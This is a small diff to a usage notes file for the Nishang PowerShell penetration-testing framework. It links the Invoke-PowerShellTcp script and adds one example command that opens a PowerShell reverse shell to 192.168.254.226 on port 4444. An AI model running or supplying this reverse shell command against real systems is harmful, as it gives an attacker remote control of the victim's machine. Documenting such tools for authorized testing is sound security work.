@@ -5,3 +5,4 @@
 ## Sample Usage
 Invoke-PowerShellTcp
 * https://github.com/samratashok/nishang/blob/master/Shells/Invoke-PowerShellTcp.ps1
+* Reverse shell: PS > Invoke-PowerShellTcp -Reverse -IPAddress 192.168.254.226 -Port 4444
